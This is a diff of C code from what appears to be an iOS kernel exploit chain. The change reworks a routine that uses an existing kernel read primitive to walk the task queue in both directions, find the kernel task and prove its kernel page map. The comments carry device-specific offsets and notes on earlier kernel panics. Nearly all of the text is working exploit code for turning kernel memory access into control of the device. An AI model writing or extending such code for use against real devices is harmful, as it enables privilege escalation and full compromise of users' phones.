@@ -283,70 +283,24 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
     return true;
 }
 
-static bool ds_find_kernel_pmap(uint64_t self_task,
-                                uint64_t kernel_base, uint64_t probe_va,
+/// Round 51 scan, applied per task (round 56): scan task.map × map.pmap candidates;
+/// the kernel-map hop is identified by ITS OWN links invariant (kernel map: start
+/// inside the kernel VA range, start < end — vm_map.h:207-212 — the kernel map is
+/// the ONLY map whose links cover kernel VAs), and the pmap hop by the (tte, ttep)
+/// pair plus the full alias proof deciding.
+static bool ds_kernel_task_scan(uint64_t task, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
-    // kernel_task's pmap is the kernel pmap. Walk the tasks queue to the sentinel,
-    // then take head.next (= kernel_task, the first task ever created).
-    //
-    // Sentinel detection (round 49): the `tasks` queue head is a standalone
-    // queue_head_t in the KERNEL IMAGE, NOT inside the zone map where live tasks
-    // live. Round 54 device ground truth (DarkSwordLog.txt round-53): the head sits
-    // at kernel_base + 0x24F84F8 (~38.7 MiB) — the old [kernel_base, +32 MiB) window
-    // was a guess and MISSED it, so the walk stepped onto the head, read head+0x30
-    // (garbage 0x55d4a800) and died. On iOS 16 every other kernel region lives BELOW
-    // kernel_base (zone map 0xffffffdc-0xffffffef, phystokv aperture 0xffffffe8…,
-    // kernel VM 0xfffffe…), so "kernel VA >= kernel_base" is the right candidate
-    // gate; the queue.h:767 backref (head.prev == cur) stays the real proof.
-    bool reached_head = false;
-    uint64_t cur = self_task;
-    for (uint32_t step = 0; step < DS_TASKS_MAX_WALK; step++) {
-        if (ds_krw_faulted) { return false; }
-        uint64_t next = ds_read_or_zero(cur + DS_TASKS_OFFSET);
-        if (!ds_kaddr_plausible(next)) {
-            DS_LOG("chain: tasks walk DIED at step %u: task %#llx +0x30 read %#llx",
-                   step, (unsigned long long)cur, (unsigned long long)next);
-            return false;
-        }
-
-        if (next >= kernel_base) {
-            const uint64_t head_prev = ds_read_or_zero(next + 8);
-            if (head_prev == cur) {
-                const uint64_t first_task = ds_read_or_zero(next);
-                DS_LOG("chain: %#llx is the tasks QUEUE HEAD — first task %#llx (kernel_task)",
-                       (unsigned long long)next, (unsigned long long)first_task);
-                if (!ds_kaddr_plausible(first_task)) { return false; }
-                cur = first_task;
-                reached_head = true;
-                break;
-            }
-            DS_LOG("chain: %#llx in kernel image but prev %#llx ≠ cur %#llx — not our sentinel",
-                   (unsigned long long)next, (unsigned long long)head_prev,
-                   (unsigned long long)cur);
-            return false;
-        }
-        cur = next;
-    }
-    if (!reached_head) {
-        DS_LOG_ERR("chain: tasks walk hit the %u-step cap without reaching the head",
-                   DS_TASKS_MAX_WALK);
-        return false;
-    }
-
-    // cur = kernel_task. Round 51: scan task.map × map.pmap candidates; the kernel-map
-    // hop is identified by ITS OWN links invariant (kernel map: start inside the kernel
-    // VA range, start < end — vm_map.h:207-212), and the pmap hop by the same
-    // (tte, ttep) geometry + the full alias proof deciding.
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return false; }
         const uint64_t map_off = ds_task_map_candidates[m];
-        const uint64_t map = ds_read_or_zero(cur + map_off);
+        const uint64_t map = ds_read_or_zero(task + map_off);
         if (!ds_kaddr_plausible(map)) { continue; }
         const uint64_t start = ds_read_or_zero(map + 0x20);
         const uint64_t end = ds_read_or_zero(map + 0x28);
-        DS_LOG("chain: kernel map@0x%llx %#llx links start %#llx end %#llx",
-               (unsigned long long)map_off, (unsigned long long)map,
-               (unsigned long long)start, (unsigned long long)end);
+        DS_LOG("chain: task %#llx map@0x%llx %#llx links start %#llx end %#llx",
+               (unsigned long long)task, (unsigned long long)map_off,
+               (unsigned long long)map, (unsigned long long)start,
+               (unsigned long long)end);
         if (!ds_kernel_va(start) || end <= start) { continue; }
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
             if (ds_krw_faulted) { return false; }
@@ -362,7 +316,43 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
             if (ds_test_kernel_pmap(pmap, bias, probe_va, out)) { return true; }
         }
     }
-    DS_LOG_ERR("chain: kernel pmap candidates did not prove against %#llx", (unsigned long long)probe_va);
+    return false;
+}
+
+static bool ds_find_kernel_pmap(uint64_t self_task,
+                                uint64_t kernel_base, uint64_t probe_va,
+                                ds_pmap_candidate *out) {
+    // kernel_task's pmap is the kernel pmap. Round 56: identify kernel_task
+    // STRUCTURALLY while walking the tasks queue — the kernel map is the only map
+    // whose links start AND end are kernel VAs, so every visited task is tested by
+    // ds_kernel_task_scan in BOTH queue directions (+0x30 next / +0x38 prev).
+    //
+    // NOTHING in the kernel image is ever read. The queue head is a static object
+    // in the image (device-proven at kernel_base + 0x24F84F8) and image pages have
+    // unmapped holes, while the primitive is not fault-safe: rounds 54/55 panicked
+    // ("Unexpected fault in kernel static region") on a speculative image read and
+    // on an under-aperture table VA (L2 at PA 0x7e1bab000, 0.5 GiB below the DRAM
+    // base — the aperture maps [gPhysBase, gPhysTop) only). A pointer that would
+    // step onto the image (>= kernel_base) ends the walk UNREAD.
+    for (size_t d = 0; d < 2; d++) {
+        const uint64_t link_off = DS_TASKS_OFFSET + (d == 0 ? 0 : 8);
+        uint64_t cur = self_task;
+        for (uint32_t step = 0; step < DS_TASKS_MAX_WALK; step++) {
+            if (ds_krw_faulted) { return false; }
+            const uint64_t next = ds_read_or_zero(cur + link_off);
+            if (!ds_kaddr_plausible(next) || next >= kernel_base) {
+                DS_LOG("chain: tasks walk dir %zu stopped at step %u: task %#llx "
+                       "+0x%llx read %#llx (queue end, corrupt link, or sentinel — not read)",
+                       d, step, (unsigned long long)cur,
+                       (unsigned long long)link_off, (unsigned long long)next);
+                break;
+            }
+            if (ds_kernel_task_scan(next, probe_va, out)) { return true; }
+            cur = next;
+        }
+        if (ds_krw_faulted) { return false; }
+    }
+    DS_LOG_ERR("chain: no task with a kernel map in either queue direction");
     return false;
 }
 
